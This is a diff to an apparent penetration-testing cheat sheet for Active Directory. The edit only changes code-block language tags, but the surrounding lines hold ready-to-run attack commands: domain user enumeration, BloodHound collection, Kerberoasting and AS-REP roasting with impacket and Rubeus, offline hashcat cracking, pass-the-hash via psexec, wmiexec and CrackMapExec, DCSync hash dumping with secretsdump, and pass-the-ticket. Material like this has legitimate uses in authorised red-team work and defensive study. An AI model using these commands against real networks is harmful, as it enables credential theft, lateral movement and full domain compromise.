@@ -43,7 +43,7 @@ Replace `domain.com`, example identities, `192.0.2.20`, and uppercase hash or ti
 <summary>Enumeration</summary>
 
 {% code title="List all domain users" overflow="wrap" %}
-```text
+```batch
 net user /domain
 ```
 {% endcode %}
@@ -61,13 +61,13 @@ nltest /dclist:<domain>
 {% endcode %}
 
 {% code title="PowerShell: enumerate all AD users" overflow="wrap" %}
-```text
+```powershell
 Get-ADUser -Filter * -Properties * | Select Name,SamAccountName,Enabled
 ```
 {% endcode %}
 
 {% code title="PowerShell: Domain Admins members" overflow="wrap" %}
-```text
+```powershell
 Get-ADGroupMember "Domain Admins" | Select Name,SamAccountName
 ```
 {% endcode %}
@@ -79,7 +79,7 @@ ldapsearch -H ldap://<DC_IP> -x -b "dc=domain,dc=com" "(objectClass=user)" sAMAc
 {% endcode %}
 
 {% code title="BloodHound collection" overflow="wrap" %}
-```text
+```bash
 bloodhound-python -u user -p pass -d domain.com -c All --zip
 ```
 {% endcode %}
@@ -91,19 +91,19 @@ bloodhound-python -u user -p pass -d domain.com -c All --zip
 <summary>Kerberoasting</summary>
 
 {% code title="impacket: get TGS hashes" overflow="wrap" %}
-```text
+```bash
 python3 GetUserSPNs.py domain.com/user:password -dc-ip <DC_IP> -request
 ```
 {% endcode %}
 
 {% code title="Windows: Kerberoast all SPNs" overflow="wrap" %}
-```text
+```batch
 Rubeus.exe kerberoast /outfile:hashes.txt
 ```
 {% endcode %}
 
 {% code title="Crack TGS-REP hashes offline" overflow="wrap" %}
-```text
+```bash
 hashcat -m 13100 -a 0 hashes.txt rockyou.txt
 ```
 {% endcode %}
@@ -115,19 +115,19 @@ hashcat -m 13100 -a 0 hashes.txt rockyou.txt
 <summary>AS-REP Roasting</summary>
 
 {% code title="Get AS-REP for accounts with no pre-auth" overflow="wrap" %}
-```text
+```bash
 python3 GetNPUsers.py domain.com/ -dc-ip <DC_IP> -usersfile users.txt -no-pass
 ```
 {% endcode %}
 
 {% code title="Windows AS-REP roasting" overflow="wrap" %}
-```text
+```batch
 Rubeus.exe asreproast /outfile:asrep_hashes.txt
 ```
 {% endcode %}
 
 {% code title="Crack AS-REP hashes" overflow="wrap" %}
-```text
+```bash
 hashcat -m 18200 -a 0 asrep_hashes.txt rockyou.txt
 ```
 {% endcode %}
@@ -139,19 +139,19 @@ hashcat -m 18200 -a 0 asrep_hashes.txt rockyou.txt
 <summary>Pass-the-Hash</summary>
 
 {% code title="impacket: PtH with psexec" overflow="wrap" %}
-```text
+```bash
 python3 psexec.py -hashes :NTLM_HASH domain/user@target
 ```
 {% endcode %}
 
 {% code title="CrackMapExec: PtH SMB" overflow="wrap" %}
-```text
+```bash
 crackmapexec smb target -u user -H NTLM_HASH
 ```
 {% endcode %}
 
 {% code title="impacket: PtH WMI exec" overflow="wrap" %}
-```text
+```bash
 python3 wmiexec.py -hashes :NTLM_HASH domain/user@target
 ```
 {% endcode %}
@@ -163,7 +163,7 @@ python3 wmiexec.py -hashes :NTLM_HASH domain/user@target
 <summary>DCSync</summary>
 
 {% code title="Dump all domain hashes" overflow="wrap" %}
-```text
+```bash
 python3 secretsdump.py domain/user:pass@<DC_IP>
 ```
 {% endcode %}
@@ -199,13 +199,13 @@ mimikatz # kerberos::ptt ticket.kirbi
 <summary>Pass-the-Ticket</summary>
 
 {% code title="Inject ticket into current session" overflow="wrap" %}
-```text
+```batch
 Rubeus.exe ptt /ticket:<base64_ticket>
 ```
 {% endcode %}
 
 {% code title="Get service ticket" overflow="wrap" %}
-```text
+```bash
 python3 getST.py -spn cifs/<target> -impersonate Administrator domain.com/user:pass
 ```
 {% endcode %}
